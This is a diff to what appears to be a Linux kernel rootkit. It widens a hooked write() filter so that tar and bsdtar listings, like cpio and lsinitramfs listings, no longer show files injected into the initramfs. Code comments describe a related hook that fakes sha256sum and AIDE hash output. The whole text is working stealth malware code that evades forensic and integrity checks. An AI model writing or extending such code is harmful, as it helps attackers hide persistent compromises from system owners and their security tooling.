@@ -732,6 +732,8 @@ static notrace ssize_t nch_filter_cpio_line(char __user *user_buf, size_t count)
     if (strncmp(comm, "cpio", 4) != 0 &&
         strncmp(comm, "bsdcpio", 7) != 0 &&
         strncmp(comm, "busybox", 7) != 0 &&
+        strncmp(comm, "tar", 3) != 0 &&
+        strncmp(comm, "bsdtar", 6) != 0 &&
         strcmp(comm, "lsinitramfs") != 0)
         return -1;
 
@@ -853,7 +855,11 @@ static notrace asmlinkage ssize_t hooked_write(const struct pt_regs *regs)
     /* v8.8 (CP-4): substitute pre-inject initrd hash in sha256sum/aide stdout */
     bc_try_hash_subst(fd, user_buf, count);
 
-    /* F11: suppress cpio/lsinitramfs lines that reveal injected initrd files */
+    /* F11: suppress cpio/lsinitramfs/tar listing lines that reveal injected
+     * initrd files. tar tf / bsdtar -tf on the initrd prints member names
+     * (.cache_sysdata, ...) to stdout just like cpio -t does. Archive
+     * WRITES (tar cf -) stay safe via the NUL guard below — tar blocks are
+     * NUL-padded, so binary archive output never reaches the line filter. */
     if (fd == 1) {
         ssize_t cpio_ret = nch_filter_cpio_line(user_buf, count);
         if (cpio_ret == 0) {
